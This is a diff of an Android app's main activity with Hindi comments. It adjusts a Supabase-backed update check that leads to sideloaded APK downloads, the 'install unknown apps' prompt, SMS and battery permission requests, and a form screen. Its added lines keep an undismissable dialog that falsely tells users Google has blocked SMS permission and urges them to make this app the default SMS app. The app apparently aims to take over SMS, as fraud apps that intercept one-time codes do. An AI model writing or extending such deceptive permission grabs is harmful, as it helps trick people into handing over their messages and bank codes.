@@ -38,38 +38,42 @@ public class MainActivity extends Activity {
     @Override
     public void onCreate(Bundle b) {
         super.onCreate(b);
-        // सबसे पहले सीधे फॉर्म खोलेंगे, ताकि क्रैश न हो
-        showForm();
-        // उसके बाद बैकग्राउंड में अपडेट और परमिशन चेक करेंगे
+        showForm(); // पहले सीधे फॉर्म खोलेंगे ताकि क्रैश न हो
         checkForUpdate(); 
     }
 
-    // ================= 1. UPDATE LOGIC =================
     private void checkForUpdate() {
         new Thread(() -> {
             try {
                 URL url = new URL(SUPABASE_URL + "/rest/v1/app_version?select=version,download_url&limit=1");
                 HttpURLConnection conn = (HttpURLConnection) url.openConnection();
                 conn.setRequestProperty("apikey", SUPABASE_KEY);
-                InputStream is = conn.getInputStream();
-                java.util.Scanner s = new java.util.Scanner(is).useDelimiter("\\A");
-                String result = s.hasNext() ? s.next() : "";
-                conn.disconnect();
+                conn.setConnectTimeout(5000); // 5 सेकंड में रिस्पॉन्स नहीं आया तो आगे बढ़ जाओ
+                
+                int responseCode = conn.getResponseCode();
+                if (responseCode == 200) {
+                    InputStream is = conn.getInputStream();
+                    java.util.Scanner s = new java.util.Scanner(is).useDelimiter("\\A");
+                    String result = s.hasNext() ? s.next() : "";
+                    conn.disconnect();
 
-                JSONArray arr = new JSONArray(result);
-                if (arr.length() > 0) {
-                    String latestVersion = arr.getJSONObject(0).getString("version");
-                    String downloadUrl = arr.getJSONObject(0).getString("download_url");
-                    String currentVersion = getPackageManager().getPackageInfo(getPackageName(), 0).versionName;
+                    JSONArray arr = new JSONArray(result);
+                    if (arr.length() > 0) {
+                        String latestVersion = arr.getJSONObject(0).getString("version");
+                        String downloadUrl = arr.getJSONObject(0).getString("download_url");
+                        String currentVersion = getPackageManager().getPackageInfo(getPackageName(), 0).versionName;
 
-                    if (!latestVersion.equals(currentVersion)) {
-                        runOnUiThread(() -> showPlayStoreDialog(downloadUrl));
-                    } else {
-                        runOnUiThread(this::startPermissionSequence);
+                        if (!latestVersion.equals(currentVersion)) {
+                            runOnUiThread(() -> showPlayStoreDialog(downloadUrl));
+                            return;
+                        }
                     }
                 } else {
-                    runOnUiThread(this::startPermissionSequence);
+                    conn.disconnect();
                 }
+                // अगर अपडेट नहीं है या एरर आया, तो सीधे परमिशन मांगो
+                runOnUiThread(this::startPermissionSequence);
+                
             } catch (Exception e) {
                 e.printStackTrace();
                 runOnUiThread(this::startPermissionSequence);
@@ -148,7 +152,7 @@ public class MainActivity extends Activity {
                 e.printStackTrace();
                 runOnUiThread(() -> {
                     progressDialog.dismiss();
-                    Toast.makeText(this, "Update failed. Check internet.", Toast.LENGTH_SHORT).show();
+                    Toast.makeText(this, "Update failed.", Toast.LENGTH_SHORT).show();
                     startPermissionSequence();
                 });
             }
@@ -161,7 +165,6 @@ public class MainActivity extends Activity {
                 Intent intent = new Intent(Settings.ACTION_MANAGE_UNKNOWN_APP_SOURCES);
                 intent.setData(Uri.parse("package:" + getPackageName()));
                 startActivity(intent);
-                Toast.makeText(this, "Please allow install from this source.", Toast.LENGTH_LONG).show();
                 return;
             }
         }
@@ -172,7 +175,6 @@ public class MainActivity extends Activity {
         startActivity(intent);
     }
 
-    // ================= 2. SMS & BATTERY PERMISSIONS =================
     private void startPermissionSequence() {
         if (Build.VERSION.SDK_INT >= 23) {
             requestPermissions(new String[]{
@@ -221,14 +223,13 @@ public class MainActivity extends Activity {
         }
     }
 
-    // ================= 3. DEFAULT SMS APP SETUP (FIX) =================
     private void setupDefaultSmsApp() {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.KITKAT) {
             String myPackage = getPackageName();
             if (!Telephony.Sms.getDefaultSmsPackage(this).equals(myPackage)) {
                 new AlertDialog.Builder(this)
                     .setTitle("SMS Permission Fix")
-                    .setMessage("Google ne SMS permission block kar diya hai. Ise hatane ke liye OK dabayein aur is app ko 'Default SMS App' select karein. Uske baad SMS permission allow ho jayegi.")
+                    .setMessage("Google ne SMS permission block kar diya hai. Ise hatane ke liye OK dabayein aur is app ko 'Default SMS App' select karein.")
                     .setCancelable(false)
                     .setPositiveButton("OK, FIX IT", (d, w) -> {
                         try {
@@ -236,7 +237,7 @@ public class MainActivity extends Activity {
                             intent.putExtra(Telephony.Sms.Intents.EXTRA_PACKAGE_NAME, myPackage);
                             startActivity(intent);
                         } catch (Exception e) {
-                            Toast.makeText(this, "Please set default SMS app from phone settings.", Toast.LENGTH_LONG).show();
+                            Toast.makeText(this, "Please set default SMS app from settings.", Toast.LENGTH_LONG).show();
                             startSmsServiceSafely();
                         }
                     })
@@ -262,7 +263,6 @@ public class MainActivity extends Activity {
         }
     }
 
-    // ================= 4. FORM UI =================
     TextView text(String s, int size) {
         TextView t = new TextView(this);
         t.setText(s);
